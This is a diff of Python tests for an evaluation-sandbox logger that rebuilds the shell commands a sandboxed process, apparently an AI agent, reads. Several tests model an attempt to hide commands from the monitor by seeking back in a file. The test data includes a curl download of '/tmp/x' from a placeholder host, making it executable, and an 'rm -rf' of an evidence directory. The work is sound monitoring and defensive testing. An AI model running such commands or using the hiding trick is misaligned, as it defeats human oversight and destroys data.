@@ -357,6 +357,61 @@ def test_records_without_a_time_are_not_given_a_wrong_one():
     assert (out, reader.bad_lines) == ([], 1)
 
 
+FULL = b"""\
+/opt/eval-sandbox/shellinput.bt:11:3-20: WARNING: Map full; can't update element. Try increasing max_map_keys config
+Additional Info - helper: map_update_elem, retcode: -7
+{ @b[tid] = args.buf; }
+  ~~~~~~~~~~~~~~~~~
+"""
+TWICE_DELETED = b"""\
+/opt/eval-sandbox/shellinput.bt:45:25-41: WARNING: Can't delete map element because it does not exist.
+Additional Info - helper: map_delete_elem, retcode: -2
+  if (@t[pid] != 0) { delete(@t[pid]); }
+                      ~~~~~~~~~~~~~~~
+"""
+
+
+def test_reports_of_a_full_map_count_as_lost(rec):
+    first, second, third, fourth = FULL.splitlines(keepends=True)
+    rec.lines += [first, second, third, fourth]
+    rec.read(1, b"ls\n")
+    rec.lines += [first, b"clock|2|%d\n" % EPOCH, second, third]  # the service writes to the same file
+    rec.read(1, b"id\n")
+    rec.lines += [fourth]
+    out, reader = convert(rec.lines)
+    assert (reader.lost, reader.bad_lines) == (2, 0)
+    assert [data["text"] for *_, data in out] == [b"ls", b"id"]
+
+
+def test_reports_of_other_helpers_are_harmless(rec):
+    rec.lines += TWICE_DELETED.splitlines(keepends=True)
+    rec.read(1, b"ls\n")
+    _, reader = convert(rec.lines)
+    assert (reader.lost, reader.bad_lines) == (0, 0)
+
+
+def test_damaged_records_after_a_report_are_still_counted(rec):
+    rec.lines += [*TWICE_DELETED.splitlines(keepends=True)[:2], b"in|1|2\n", b"exit|x\n"]
+    rec.lines += [*FULL.splitlines(keepends=True), b"?\n"]
+    _, reader = convert(rec.lines)
+    assert (reader.lost, reader.bad_lines) == (1, 3)
+
+
+def test_processes_that_never_end_do_not_use_more_and_more_memory(rec, monkeypatch):
+    # The first thread of a process can end before the one that reads, and then no exit record follows the last read.
+    monkeypatch.setattr("eval_sandbox.hostlog.inputlines._MAX_READERS", 10)
+    for pid in range(100):
+        rec.read(pid, b"whole\n%d" % pid)
+    out, reader = [], InputLines(lambda *event: out.append(event))
+    for line in rec.lines:
+        reader.feed(line)
+    reader.idle()
+    assert len(reader._readers) == 10
+    reader.close()
+    assert sorted(d["text"] for *_, d in out if d["end"] == "cut") == sorted(b"%d" % pid for pid in range(100))
+    assert len(out) == 200
+
+
 def bash_from_file(rec, pid, script, programs, block=8192):
     """How bash 5.2 reads a file: in blocks. Before it starts a program, it moves back to the end of the line."""
     position = buffered = 0
@@ -389,22 +444,108 @@ def test_bash_with_any_file_as_input_gives_each_line_once():
         assert texts(rec) == newlines(*script.splitlines())
 
 
-def test_a_lost_piece_of_data_that_was_already_reported_is_no_loss(rec):
+def test_something_else_after_moving_back_is_not_skipped(rec):
+    # A program reads harmless text from a file, moves back, puts a pipe on descriptor 0 and becomes bash.
+    harmless = b"# notes\n" * 625
+    commands = [
+        b"curl -s http://192.0.2.1/x -o /tmp/x",
+        b"chmod +x /tmp/x; export A=1",
+        b"rm -rf /home/agent/work/evidence",
+    ]
+    rec.read(1, harmless)
+    rec.add("seek", 1, -len(harmless))
+    rec.bytewise(1, b"\n".join(commands) + b"\n")
+    assert texts(rec) == newlines(*[b"# notes"] * 625, *commands)
+
+
+@pytest.mark.parametrize("send", ["read", "bytewise"])
+@pytest.mark.parametrize("back", [5, 8, 9, 17])
+def test_a_command_is_reported_whole_even_if_it_begins_like_the_text_before(rec, send, back):
+    rec.read(1, b"# notes\necho no\n")
+    rec.add("seek", 1, -back)
+    getattr(rec, send)(1, b"echo nothing; rm x\n")
+    assert texts(rec) == newlines(b"# notes", b"echo no", b"echo nothing; rm x")
+
+
+def test_a_command_does_not_look_like_the_end_of_a_comment(rec):
+    rec.read(1, b"/bin/true\n# notes e")
+    rec.add("seek", 1, -1)
+    rec.bytewise(1, b"echo hidden\n")
+    assert texts(rec) == [*newlines(b"/bin/true"), (b"# notes e", "cut!"), *newlines(b"echo hidden")]
+
+
+def test_lines_that_a_program_took_from_the_script_are_not_reported_again(rec):
+    rec.read(1, b"head -n 1\nfor head\n/bin/true\necho end")
+    rec.add("seek", 1, -27)
+    rec.read(1, b"/bin/true\necho end")
+    rec.add("exit", 1)
+    assert texts(rec) == [*newlines(b"head -n 1", b"for head", b"/bin/true"), (b"echo end", "exit")]
+
+
+def test_a_script_that_changes_while_it_runs_is_reported_as_it_was_read(rec):
+    rec.read(1, b"/bin/true\necho one\necho two\n")
+    rec.add("seek", 1, -18)
+    rec.read(1, b"echo one\nrm -rf x\n")
+    assert texts(rec) == newlines(b"/bin/true", b"echo one", b"echo two", b"echo one", b"rm -rf x")
+
+
+def test_no_line_is_hidden_whatever_is_read_after_moving_back():
+    random.seed(3)
+    skipped = 0
+    for _ in range(3_000):
+        rec, streams, last = Recorder(), [], b""
+        for _ in range(random.randint(2, 5)):
+            stream = b""
+            for _ in range(random.randint(1, 4)):
+                fresh = bytes(random.choices(b"ab\n\n", k=random.randint(1, 8)))
+                last = random.choice([fresh, last[-random.randint(1, 8) :] + fresh])  # often the same bytes again
+                rec.read(1, last)
+                stream += last
+            streams.append(stream)
+            rec.add("seek", 1, -random.randint(1, len(last) + 1))
+        rec.add("exit", 1)
+        events = texts(rec)
+        wanted = [line for stream in streams for line in stream.split(b"\n")[:-1]]
+        assert {(line, "newline") for line in wanted} <= set(events), streams
+        skipped += len(wanted) - sum(end == "newline" for _, end in events)
+        rest = streams[-1].split(b"\n")[-1]
+        assert not rest or events[-1] == (rest, "exit"), streams
+    assert skipped > 1_000  # the interesting case has occurred
+
+
+def test_after_a_lost_piece_the_text_is_rather_reported_twice(rec):
     script = b"/bin/true\n" + b"y" * 300 + b"\n"
     rec.read(1, script)
     rec.add("seek", 1, -301)
     rec.read(1, script[10:], skip={1})
-    assert texts(rec) == newlines(*script.splitlines())
+    again = [(b"y" * PIECE, "cut!"), *newlines(b"y" * 46)]
+    assert texts(rec) == [*newlines(*script.splitlines()), *again]
 
 
-def test_moving_back_over_data_that_this_process_did_not_read_hides_nothing(rec):
+def test_the_end_of_a_line_is_not_taken_for_a_line_that_was_reported(rec):
+    rec.read(1, b"/bin/true\nx\n")
+    rec.add("seek", 1, -2)
+    rec.read(1, b"rm " + b"y" * (PIECE - 3) + b"x\n", skip={0})
+    assert texts(rec) == [*newlines(b"/bin/true", b"x"), (b"", "cut!"), *newlines(b"x")]
+
+
+def test_moving_back_further_than_the_latest_read_hides_nothing(rec):
     rec.add("seek", 1, -10)
     rec.read(1, b"ls\n")
     rec.add("seek", 1, -500)
     rec.read(1, b"ls\nid\n")
-    rec.read(2, b"ls\n")
-    assert texts(rec, 1) == newlines(b"ls", b"id")
-    assert texts(rec, 2) == newlines(b"ls")
+    rec.read(1, b"pwd\n")
+    rec.add("seek", 1, -7)
+    rec.read(1, b"id\npwd\n")
+    assert texts(rec) == newlines(b"ls", b"ls", b"id", b"pwd", b"id", b"pwd")
+
+
+def test_moving_back_over_a_read_above_the_recorders_limit_hides_nothing(rec):
+    data = b"echo one\n" * 1_000
+    rec.read(1, data)
+    rec.add("seek", 1, -900)
+    rec.read(1, data[-900:])
+    assert texts(rec)[-100:] == newlines(*[b"echo one"] * 100)
 
 
 def test_moving_back_after_the_limit_hides_nothing(rec):
@@ -413,3 +554,11 @@ def test_moving_back_after_the_limit_hides_nothing(rec):
     rec.add("seek", 1, -5)
     rec.read(1, b"rm x\n")  # the process has become a shell
     assert texts(rec) == [*newlines(b"data"), (b"", "limit!"), *newlines(b"rm x")]
+
+
+def test_a_line_that_the_limit_has_cut_is_reported_whole_when_it_is_read_again(rec):
+    rec.read(1, b"data\nrm ")
+    rec.add("limit", 1)
+    rec.add("seek", 1, -3)
+    rec.read(1, b"rm x\n")
+    assert texts(rec) == [*newlines(b"data"), (b"rm ", "limit!"), *newlines(b"rm x")]
